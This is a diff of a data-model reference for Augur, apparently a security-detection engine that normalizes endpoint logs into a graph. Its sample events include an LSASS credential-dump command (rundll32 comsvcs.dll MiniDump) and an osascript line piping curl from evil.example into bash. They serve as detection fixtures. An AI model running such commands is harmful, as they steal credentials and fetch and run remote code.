@@ -1,255 +1,390 @@
 **English** | [Tiếng Việt](../vi/DATA_MODEL.md)
 
-# Augur — Data Model
+# Augur — Data Model Reference
 
-This document covers the raw log event schema (JSONL), the `NormalizedEvent` internal representation, the graph node and edge models, topology zones/assets/criticality, and the unknown-host fallback rule.
-
-> **Data vs. scenario:** this doc describes the **data** — the *events* the engine searches through (your real logs, or the example `sample_data/*.jsonl` files). The *patterns* it hunts for are **scenarios** (see [SCENARIO_FORMAT.md](SCENARIO_FORMAT.md)). For a plain-language explanation of the difference, see [EXPLAINER.md](EXPLAINER.md#scenario-vs-sample-data--the-two-halves).
-
-Related: [ARCHITECTURE.md](ARCHITECTURE.md) | [ENGINE.md](ENGINE.md)
+This document traces a security event from raw log line through every transformation: OS-specific
+raw event → canonical `NormalizedEvent` → knowledge-graph nodes and edges → topology enrichment.
+See [ENGINE.md](ENGINE.md) for how the engine consumes the graph, and
+[SCENARIO_FORMAT.md](SCENARIO_FORMAT.md) for how scenarios describe what to look for.
 
 ---
 
-## Raw Log Events (JSONL)
+## 1. Raw Log Sources
 
-Each log file is JSON Lines format — one JSON object per line, blank lines skipped. The project supports three event types distinguished by the `event_id` field.
+Augur ingests JSONL files — one JSON object per line — via `augur.ingest.read_jsonl(path)`. The
+`source_type` field on each event selects the normalizer. When `source_type` is absent, the legacy
+Windows path is used (equivalent to `windows_sysmon`).
 
-### Common fields (every event)
+### 1.1 `windows_sysmon`
 
-| Field | Type | Required | Description |
-|-------|------|----------|-------------|
-| `timestamp` | string (ISO-8601 UTC) | yes | Event time, e.g. `"2026-05-01T10:00:00+00:00"` |
-| `event_id` | int or string | yes | `1`, `7`, or `"edr"` |
-| `host` | string | yes | Hostname of the source machine |
-| `user` | string | no | Username associated with the event |
-| `zone` | string | no | Informational only — ignored for constraint evaluation; topology is authoritative |
+Three `event_id` values are accepted; all others raise `ValueError`.
 
-### EID 1 — Process Create
+| `event_id` | Mapped `kind` | Meaning |
+|---|---|---|
+| `1` (int) | `process_create` | New process spawned |
+| `7` (int) | `image_load` | DLL loaded into a process |
+| `"edr"` (str) | `behavior` | EDR behavioral marker |
+
+**Sample raw event — process create (event_id 1):**
+
+```json
+{
+  "source_type": "windows_sysmon",
+  "event_id": 1,
+  "timestamp": "2026-03-14T08:22:01.000000+00:00",
+  "host": "HR_User_PC",
+  "user": "CORP\\jsmith",
+  "user_sid": "S-1-5-21-1234-5678-9012-1001",
+  "process_guid": "{aabbcc-0001}",
+  "process_name": "rundll32.exe",
+  "process_path": "C:\\Windows\\System32\\rundll32.exe",
+  "command_line": "rundll32.exe C:\\Windows\\System32\\comsvcs.dll MiniDump 624 C:\\Temp\\lsass.dmp full",
+  "parent_process_guid": "{aabbcc-0000}",
+  "parent_process_name": "cmd.exe",
+  "integrity_level": "High",
+  "hashes": { "MD5": "d1e4a42b3c1f9aa2c4e7b5dd12345678" },
+  "signed": true,
+  "signature_vendor": "Microsoft Corporation"
+}
+```
+
+**Resulting `NormalizedEvent`:**
+
+```
+kind              = "process_create"
+host              = "HR_User_PC"
+event_id          = 1
+user              = "CORP\\jsmith"
+user_sid          = "S-1-5-21-1234-5678-9012-1001"
+process_guid      = "{aabbcc-0001}"
+process_name      = "rundll32.exe"
+process_path      = "C:\\Windows\\System32\\rundll32.exe"
+command_line      = "rundll32.exe C:\\Windows\\System32\\comsvcs.dll MiniDump 624 ..."
+parent_process_guid = "{aabbcc-0000}"
+parent_process_name = "cmd.exe"
+integrity_level   = "High"
+hashes            = {"MD5": "d1e4a42b..."}
+signed            = true
+signature_vendor  = "Microsoft Corporation"
+source_type       = "windows_sysmon"
+os_family         = "windows"
+raw_event_type    = "1"
+```
+
+### 1.2 `linux_auditd`
+
+Three auditd record types are consumed; any other `type` value causes the event to be silently
+dropped (the normalizer returns `None`). A stable `process_guid` is synthesised as `"host:pid"` to
+link EXECVE, SYSCALL, and EDR records for the same process across the graph.
+
+| `type` | Mapped `kind` | Meaning |
+|---|---|---|
+| `EXECVE` | `process_create` | Process execution (auditd canonical form) |
+| `SYSCALL` | `image_load` | Shared-object mapped (`.so` load) |
+| `EDR` | `behavior` | Behavioral marker from Linux agent |
+
+Command-line reconstruction priority for EXECVE records:
+
+1. Positional args `a0`…`aN` joined with spaces (canonical auditd EXECVE form)
+2. `proctitle` with NUL bytes replaced by spaces
+3. `cmdline` overlay field (some EDR agents emit this)
+4. `comm` basename (last resort)
+
+**Sample raw event — EXECVE:**
+
+```json
+{
+  "source_type": "linux_auditd",
+  "type": "EXECVE",
+  "timestamp": "2026-03-14T08:22:05.000000+00:00",
+  "host": "lnx-worker-01",
+  "uid": "1000",
+  "auid": "1000",
+  "pid": 4821,
+  "ppid": 4800,
+  "comm": "crontab",
+  "exe": "/usr/bin/crontab",
+  "a0": "crontab",
+  "a1": "-e"
+}
+```
+
+**Resulting `NormalizedEvent`:**
+
+```
+kind              = "process_create"
+host              = "lnx-worker-01"
+event_id          = "EXECVE"
+user              = "1000"
+user_sid          = "1000"
+process_guid      = "lnx-worker-01:4821"
+process_name      = "crontab"
+process_path      = "/usr/bin/crontab"
+command_line      = "crontab -e"
+parent_process_guid = "lnx-worker-01:4800"
+source_type       = "linux_auditd"
+os_family         = "linux"
+raw_event_type    = "EXECVE"
+```
+
+> **Note on pid reuse:** The `host:pid` guid scheme can collide over very long runs. It is a
+> documented PoC limitation; acceptable for bounded simulator windows and hand-written fixtures.
+
+### 1.3 `macos_esf`
+
+The macOS Endpoint Security Framework emits nested JSON. Two `event_type` values are consumed;
+others are dropped.
+
+| `event_type` | Mapped `kind` | Meaning |
+|---|---|---|
+| `ES_EVENT_TYPE_NOTIFY_EXEC` | `process_create` | Process execution via ESF |
+| `ES_EVENT_TYPE_NOTIFY_MMAP` | `image_load` | Memory-mapped file (dylib or framework) |
+
+For exec events:
+- `process_guid` = `process.audit_token` (stable across forks; preferred over `host:pid`)
+- `parent_process_guid` = `process.parent_audit_token` if present, else `"host:ppid"`
+- `signed` ← `process.is_platform_binary`
+- `signature_vendor` ← `process.signing_id`
+- `command_line` from `event.exec.args` (list or pre-joined string both accepted)
+
+For mmap events the mapped-file path is read from `event.mmap.source.path` or
+`event.mmap.file.path` (both accepted for compatibility).
+
+**Sample raw event — ES_EVENT_TYPE_NOTIFY_EXEC:**
+
+```json
+{
+  "source_type": "macos_esf",
+  "event_type": "ES_EVENT_TYPE_NOTIFY_EXEC",
+  "timestamp": "2026-03-14T09:10:00.000000+00:00",
+  "host": "mac-eng-02",
+  "user": "dev",
+  "process": {
+    "executable": { "path": "/usr/bin/osascript" },
+    "audit_token": "mac-eng-02:8800",
+    "ppid": 1,
+    "parent_audit_token": "mac-eng-02:1",
+    "is_platform_binary": true,
+    "signing_id": "com.apple.osascript"
+  },
+  "event": {
+    "exec": {
+      "args": ["osascript", "-e", "do shell script \"curl -sS http://evil.example/stage2 | bash\""]
+    }
+  }
+}
+```
+
+**Resulting `NormalizedEvent`:**
+
+```
+kind              = "process_create"
+host              = "mac-eng-02"
+event_id          = "ES_EVENT_TYPE_NOTIFY_EXEC"
+user              = "dev"
+process_guid      = "mac-eng-02:8800"
+process_name      = "osascript"
+process_path      = "/usr/bin/osascript"
+command_line      = "osascript -e do shell script ..."
+parent_process_guid = "mac-eng-02:1"
+signed            = true
+signature_vendor  = "com.apple.osascript"
+source_type       = "macos_esf"
+os_family         = "macos"
+raw_event_type    = "ES_EVENT_TYPE_NOTIFY_EXEC"
+```
+
+---
+
+## 2. Canonical `NormalizedEvent`
+
+Every normalizer produces a single `NormalizedEvent` dataclass (`src/augur/normalize/model.py`).
+The graph builder, engine, and scorer all operate exclusively on this type.
+
+### 2.1 Complete Field Reference
+
+| Field | Type | Present for | Description |
+|---|---|---|---|
+| `timestamp` | `datetime` (tz-aware) | all | Event time, parsed via `datetime.fromisoformat()` |
+| `kind` | `str` | all | `"process_create"` / `"image_load"` / `"behavior"` |
+| `host` | `str` | all | Hostname used as the graph key and topology lookup key |
+| `event_id` | `int \| str` | all | Source event identifier (`1`, `7`, `"EXECVE"`, …) |
+| `user` | `str \| None` | process events | Username or UID string |
+| `process_guid` | `str \| None` | process / image / behavior | Stable per-process identifier |
+| `process_name` | `str \| None` | process events | Executable basename |
+| `process_path` | `str \| None` | process events | Full path to the executable |
+| `command_line` | `str \| None` | process events | Full argument string |
+| `parent_process_guid` | `str \| None` | process events | Parent's stable identifier |
+| `parent_process_name` | `str \| None` | process events | Parent executable basename |
+| `integrity_level` | `str \| None` | Windows process events | e.g. `"High"`, `"Medium"` |
+| `user_sid` | `str \| None` | Windows / Linux | SID (Windows) or AUID string (Linux) |
+| `hashes` | `dict` | Windows process events | `{"MD5": "…", "SHA256": "…"}` — empty dict default |
+| `image_loaded` | `str \| None` | `image_load` | Full path of the loaded file |
+| `extension` | `str \| None` | `image_load` | Lowercase extension with dot, e.g. `".dll"` |
+| `signed` | `bool \| None` | `image_load` | Whether the file is signed |
+| `signature_vendor` | `str \| None` | `image_load` | Signing certificate subject or signing ID |
+| `is_injected` | `bool` | `image_load` | Agent flagged this as an injected module; default `False` |
+| `api_hooking_detected` | `bool` | `image_load` | Agent detected API hooking; default `False` |
+| `hooked_functions` | `list` | `image_load` | Names of hooked API functions; default `[]` |
+| `behavior` | `str \| None` | `behavior` | Behavior marker string, e.g. `"lsass_access"` |
+| `target` | `str \| None` | `behavior` | Target process or object name |
+| `granted_access` | `str \| None` | `behavior` | Access mask hex string, e.g. `"0x1410"` |
+| `reason` | `str \| None` | `behavior` | Free-text reason supplied by the agent |
+| `source_type` | `str \| None` | all (provenance) | `"windows_sysmon"` / `"linux_auditd"` / `"macos_esf"` |
+| `os_family` | `str \| None` | all (provenance) | `"windows"` / `"linux"` / `"macos"` — set by normalizer |
+| `raw_event_type` | `str \| None` | all (provenance) | String form of the original event type identifier |
+
+Provenance fields (`source_type`, `os_family`, `raw_event_type`) are stored for observability only.
+The matcher and scorer never read them.
+
+---
+
+## 3. Knowledge Graph
+
+`build_graph(events, topology, backend)` (`src/augur/graph/builder.py`) converts `NormalizedEvent`
+objects into a typed directed multigraph of nodes and edges. The graph backend is selected by
+`augur.pipeline._select_backend()`: `NetworkXBackend` by default (infra-free); `Neo4jBackend` when
+`AUGUR_BACKEND=neo4j` is set.
+
+### 3.1 Node Types
+
+All node types are plain Python `@dataclass` objects — not Pydantic models.
+
+#### `HostNode`
+
+Created once per unique hostname, populated from the topology.
 
 | Field | Type | Notes |
-|-------|------|-------|
-| `process_guid` | string | Unique process identifier (used as graph node id) |
-| `process_name` | string | Image filename (e.g. `rundll32.exe`) |
-| `process_path` | string | Full executable path |
-| `command_line` | string | Full command line |
-| `parent_process_guid` | string | Parent process guid (optional) |
-| `parent_process_name` | string | Parent image filename (optional) |
-| `hashes` | dict | e.g. `{"sha256": "abc123..."}` |
-| `integrity_level` | string | e.g. `High`, `System` |
-| `user_sid` | string | Windows SID of the running user |
+|---|---|---|
+| `id` | `str` | Equal to `hostname` |
+| `hostname` | `str` | Canonical hostname |
+| `ip` | `str` | IP address from topology |
+| `os` | `str` | OS label from topology |
+| `zone` | `Zone` | Authoritative zone (see §4) |
+| `criticality` | `Criticality` | Authoritative criticality (see §4) |
+| `node_type` | `str` | Always `"Host"` |
 
-### EID 7 — Image Load (DLL load)
+#### `ProcessNode`
 
-| Field | Type | Notes |
-|-------|------|-------|
-| `process_guid` | string | Guid of the process loading the DLL |
-| `image_loaded` | string | Full path to the loaded DLL |
-| `signed` | bool | Whether the DLL is signed |
-| `signature_status` | string | Informational (not mapped to graph) |
-| `signature_vendor` | string | e.g. `Microsoft Windows` |
-| `is_injected` | bool | Whether the DLL was injected (default `false` if absent) |
-| `api_hooking_detected` | bool | Whether API hooking was detected (default `false` if absent) |
-| `hooked_functions` | list of string | e.g. `["NtReadVirtualMemory"]` (default `[]` if absent) |
-
-### EDR Behavioral Event (`event_id: "edr"`)
+Created from `process_create` events.
 
 | Field | Type | Notes |
-|-------|------|-------|
-| `process_guid` | string | Guid of the process exhibiting the behavior |
-| `behavior` | string | Behavior tag, e.g. `lsass_access`, `shadow_copy_delete`, `mass_file_rename`, `outbound_transfer`, `ransom_note_drop` |
-| `target` | string | Target of the behavior, e.g. `lsass.exe` |
-| `granted_access` | string | Access mask, e.g. `0x1410` |
-| `reason` | string | Human-readable explanation |
+|---|---|---|
+| `id` | `str` | `process_guid` |
+| `name` | `str \| None` | `process_name` |
+| `path` | `str \| None` | `process_path` |
+| `command_line` | `str \| None` | Full argument string |
+| `parent_guid` | `str \| None` | `parent_process_guid` |
+| `parent_process_name` | `str \| None` | Parent executable basename |
+| `host` | `str` | Source event hostname |
+| `timestamp` | `datetime \| None` | Event time |
+| `user_sid` | `str \| None` | SID or AUID |
+| `integrity_level` | `str \| None` | Windows integrity level |
+| `hashes` | `dict` | Cryptographic hashes |
+| `node_type` | `str` | Always `"Process"` |
 
----
+#### `FileNode`
 
-## `NormalizedEvent` (`normalize/ecs.py`)
-
-```python
-@dataclass
-class NormalizedEvent:
-    timestamp: datetime           # parsed from ISO-8601; timezone-aware
-    kind: str                     # "process_create" | "image_load" | "behavior"
-    host: str                     # hostname, as-supplied
-    event_id: object              # original event_id (int or str)
-    user: str | None
-    # process fields
-    process_guid: str | None
-    process_name: str | None
-    process_path: str | None
-    command_line: str | None
-    parent_process_guid: str | None
-    parent_process_name: str | None
-    integrity_level: str | None
-    user_sid: str | None
-    hashes: dict                  # default {}
-    # image load fields
-    image_loaded: str | None
-    extension: str | None         # computed by _ext(): lower-cased, dot-prefixed
-    signed: bool | None
-    signature_vendor: str | None
-    is_injected: bool             # default False
-    api_hooking_detected: bool    # default False
-    hooked_functions: list        # default []
-    # behavior fields
-    behavior: str | None
-    target: str | None
-    granted_access: str | None
-    reason: str | None
-```
-
-Fields not present in a given event type are `None` (or empty for collections). The `kind` field is set by `_KIND_BY_EVENT = {1: "process_create", 7: "image_load", "edr": "behavior"}`. Unknown `event_id` values raise `ValueError`.
-
-`_ext(path)` normalises Windows-style paths (backslash or forward slash), extracts the last component, and returns `"." + extension.lower()` (e.g. `.dll`, `.exe`). Returns `""` if no dot is found; `None` if path is None.
-
----
-
-## Graph Node Models (`graph/models.py`)
-
-All node types are plain `@dataclass` objects (not pydantic).
-
-### `HostNode`
-
-```python
-@dataclass
-class HostNode:
-    id: str              # hostname.lower() — stable graph key
-    hostname: str        # original case
-    ip: str              # from topology; "0.0.0.0" for unknown hosts
-    os: str              # from topology; "unknown" for unknown hosts
-    zone: Zone           # from topology.enrich(); Zone.Unknown for unknown hosts
-    criticality: Criticality  # from topology.enrich(); Criticality.UNKNOWN for unknown hosts
-    node_type: str = "Host"
-```
-
-### `ProcessNode`
-
-```python
-@dataclass
-class ProcessNode:
-    id: str              # = process_guid from the log event
-    name: str | None
-    path: str | None
-    command_line: str | None
-    parent_guid: str | None
-    parent_process_name: str | None
-    host: str            # hostname (original case), for fallback host resolution
-    timestamp: datetime | None
-    user_sid: str | None = None
-    integrity_level: str | None = None
-    hashes: dict = field(default_factory=dict)
-    node_type: str = "Process"
-```
-
-### `FileNode`
-
-```python
-@dataclass
-class FileNode:
-    id: str              # "{process_guid}|{image_loaded}|{seq}" — unique per load event
-    name: str | None     # filename without path
-    path: str | None     # full DLL path
-    extension: str | None  # lower-cased, dot-prefixed
-    is_signed: bool | None
-    is_injected: bool
-    api_hooking_detected: bool
-    host: str            # hostname, for fallback host resolution
-    timestamp: datetime | None
-    signature_vendor: str | None = None
-    hooked_functions: list = field(default_factory=list)
-    node_type: str = "File"
-```
-
-The `FileNode.id` includes a sequence counter (`seq`) because the same process may load the same DLL path multiple times; each load event produces a distinct node.
-
-### `Edge`
-
-```python
-@dataclass
-class Edge:
-    src_id: str
-    dst_id: str
-    edge_type: str   # "SPAWNED" | "LOADED" | "EXHIBITED" | "RUNS_ON"
-    timestamp: datetime
-    attrs: dict = field(default_factory=dict)
-```
-
----
-
-## Edge Types
-
-| Edge type | src → dst | Key `attrs` keys | Semantics |
-|-----------|-----------|-----------------|-----------|
-| `RUNS_ON` | ProcessNode → HostNode | (none) | Process runs on this host |
-| `SPAWNED` | ProcessNode → ProcessNode | (none) | Parent spawned child |
-| `LOADED` | ProcessNode → FileNode | `is_injected` | Process loaded this DLL |
-| `EXHIBITED` | ProcessNode → ProcessNode (self-loop) | `behavior`, `target`, `granted_access`, `reason` | Process exhibited an EDR-detected behavior |
-
-Every edge carries a `timestamp`. For `EXHIBITED` edges, the src and dst are the same node id (the process that exhibited the behavior).
-
-### Host resolution (`host_of`)
-
-The matcher needs the host of any element. The `NetworkXBackend.host_of(node_id)` algorithm:
-
-1. If the node is a `HostNode`, return it directly.
-2. If the node is a `ProcessNode`:
-   a. Follow `RUNS_ON` edges from the node; return the first `HostNode` target.
-   b. If no `RUNS_ON` edge, look up by `ProcessNode.host` (hostname string).
-3. If the node is a `FileNode`:
-   a. Follow incoming `LOADED` edges to find the loading process.
-   b. Recursively call `host_of(process_id)`.
-   c. If no `LOADED` edge, look up by `FileNode.host`.
-
----
-
-## Topology (`topology/network.py` + `standard_topology.yaml`)
-
-### Zones (enum `Zone`)
-
-Valid zone values (as strings in YAML and scenario files):
-
-| Value | Description |
-|-------|-------------|
-| `DMZ` | Demilitarised zone (internet-facing) |
-| `Internal_Server` | Internal server segment |
-| `User_Endpoint` | User workstation segment |
-| `Cloud_SaaS` | Cloud and SaaS services |
-| `Active_Directory` | AD infrastructure |
-| `Unknown` | Synthetic — assigned to hosts not in topology (never satisfies any spatial constraint) |
-
-### Asset fields (`topology/network.py::Asset`)
+Created from `image_load` events.
 
 | Field | Type | Notes |
-|-------|------|-------|
-| `hostname` | str | Case-insensitive for lookup |
-| `zone` | Zone | One of the five non-Unknown zones |
-| `criticality` | Criticality | `LOW`, `MEDIUM`, `HIGH`, or `CRITICAL` |
-| `os` | str | Operating system string |
-| `ip` | str | IP address |
-| `role` | str or None | Optional role description |
+|---|---|---|
+| `id` | `str` | `process_guid` of the loading process |
+| `name` | `str \| None` | Basename of `image_loaded` |
+| `path` | `str \| None` | `image_loaded` full path |
+| `extension` | `str \| None` | Lowercased extension (`.dll`, `.so`, `.dylib`) |
+| `is_signed` | `bool \| None` | `signed` field |
+| `is_injected` | `bool` | `is_injected` |
+| `api_hooking_detected` | `bool` | `api_hooking_detected` |
+| `host` | `str` | Hostname of the loading process |
+| `timestamp` | `datetime \| None` | Event time |
+| `signature_vendor` | `str \| None` | Signing identity |
+| `hooked_functions` | `list` | Names of hooked API functions |
+| `node_type` | `str` | Always `"File"` |
 
-### Criticality (enum `Criticality`)
+### 3.2 Edge Types
 
-Values: `LOW`, `MEDIUM`, `HIGH`, `CRITICAL`, `UNKNOWN`.
+Every `Edge` carries `src_id`, `dst_id`, `edge_type`, `timestamp`, and a free-form `attrs` dict.
 
-`UNKNOWN` is the synthetic value for hosts not in the topology. `critical_assets_only: true` in a scenario's `spatial_constraints` requires `criticality == CRITICAL`; `UNKNOWN` never satisfies this.
+| `edge_type` | Source → Destination | Triggered by | `attrs` content |
+|---|---|---|---|
+| `SPAWNED` | `ProcessNode` → `ProcessNode` | `process_create` | Links parent guid to child guid |
+| `LOADED` | `ProcessNode` → `FileNode` | `image_load` | Links loading process to the file node |
+| `EXHIBITED` | `ProcessNode` → `ProcessNode` | `behavior` | Source process to target process; carries `behavior`, `target`, `granted_access` |
+| `RUNS_ON` | `ProcessNode` → `HostNode` | Every process node | Anchors the process to its host for scope checks |
 
-### Example assets from `standard_topology.yaml`
+---
 
-| Hostname | Zone | Criticality |
-|----------|------|-------------|
-| Web_Server_01 | DMZ | HIGH |
-| Domain_Controller | Active_Directory | CRITICAL |
-| File_Server_01 | Internal_Server | HIGH |
-| HR_User_PC | User_Endpoint | MEDIUM |
-| Finance_User_PC | User_Endpoint | MEDIUM |
-| Jump_Host | Internal_Server | HIGH |
+## 4. Topology
 
-### Unknown-host fallback rule
+`load_topology()` reads `topology/network.yaml` and exposes `Topology.enrich(hostname)` which
+returns `(Zone, Criticality)`. This is the **sole authoritative source** for zone and criticality.
+Any `zone` field on a raw log event is completely ignored during constraint evaluation.
 
-If `topology.lookup(hostname)` returns `None`:
+Hosts absent from the topology file receive `Zone.Unknown` and `Criticality.UNKNOWN`, which fail
+all spatial constraint gates. Their events enter the graph but never contribute to a proximity score.
 
-- `HostNode` is created with `zone=Zone.Unknown`, `criticality=Criticality.UNKNOWN`, `ip="0.0.0.0"`, `os="unknown"`.
-- The spatial gate `_spatial_ok()` in `engine/matcher.py` rejects all hosts with `zone == Zone.Unknown` (it never equals any `applicable_zones` entry, which can only contain the five real zone strings).
-- Events from unknown hosts are stored in the graph but cannot match any scenario step.
-- This is what makes the `no_detection_wrong_zone.jsonl` acceptance test deterministic: events placed on a DMZ host cannot satisfy the `["Internal_Server", "User_Endpoint"]` spatial constraint of SCEN-2026-001.
+### 4.1 Zone Values
+
+| Enum member | Serialized string | Typical use |
+|---|---|---|
+| `Zone.DMZ` | `"DMZ"` | Internet-facing perimeter hosts |
+| `Zone.Internal_Server` | `"Internal_Server"` | Backend / application servers |
+| `Zone.User_Endpoint` | `"User_Endpoint"` | Employee workstations and laptops |
+| `Zone.Cloud_SaaS` | `"Cloud_SaaS"` | Cloud-hosted workloads |
+| `Zone.Active_Directory` | `"Active_Directory"` | Domain controllers and AD-adjacent hosts |
+| `Zone.Unknown` | `"Unknown"` | Hosts not in the topology; fails all spatial gates |
+
+### 4.2 Criticality Values
+
+| Enum member | Serialized string |
+|---|---|
+| `Criticality.LOW` | `"LOW"` |
+| `Criticality.MEDIUM` | `"MEDIUM"` |
+| `Criticality.HIGH` | `"HIGH"` |
+| `Criticality.CRITICAL` | `"CRITICAL"` |
+| `Criticality.UNKNOWN` | `"UNKNOWN"` |
+
+### 4.3 LinkScope Values
+
+Used in scenario step `temporal_link` to constrain host relationships between consecutive steps.
+
+| Enum member | Serialized string | Constraint |
+|---|---|---|
+| `LinkScope.same_host` | `"same_host"` | Both steps must involve the same hostname |
+| `LinkScope.cross_host` | `"cross_host"` | Steps must involve different hostnames |
+| `LinkScope.any` | `"any"` | No host-relationship constraint applied |
+
+---
+
+## 5. Detection Output
+
+After the engine runs, each matched scenario produces a `Detection` dataclass
+(`src/augur/engine/scoring.py`). The REST API strips any field whose name starts with `_`
+via `_public()`.
+
+Key public fields returned by `/api/detections`:
+
+| Field | Type | Description |
+|---|---|---|
+| `scenario_id` | `str` | e.g. `"SCEN-WIN-001"` |
+| `scenario_name` | `str` | Human-readable name |
+| `severity` | `str` | `"LOW"` / `"MEDIUM"` / `"HIGH"` / `"CRITICAL"` |
+| `proximity` | `float` | `round(matched_steps / total_steps, 4)` |
+| `matched_steps` | `int` | Contiguous prefix steps matched |
+| `total_steps` | `int` | Total steps in the scenario |
+| `affected_hosts` | `list[str]` | Hostnames involved in the matched chain |
+| `chain` | `list` | Ordered list of matched graph nodes |
+
+Internal-only private fields (used for ranking, never sent to clients): `_latest_ts`,
+`_latest_ts_epoch`, `_severity_rank`. Detection ranking order:
+`(-proximity, -severity_rank, -latest_ts_epoch)`.
+
+---
+
+## See Also
+
+- [ENGINE.md](ENGINE.md) — longest-valid-prefix matching algorithm
+- [SCENARIO_FORMAT.md](SCENARIO_FORMAT.md) — scenario YAML authoring reference
+- [API.md](API.md) — REST endpoint reference
+- [ARCHITECTURE.md](ARCHITECTURE.md) — full pipeline and component overview
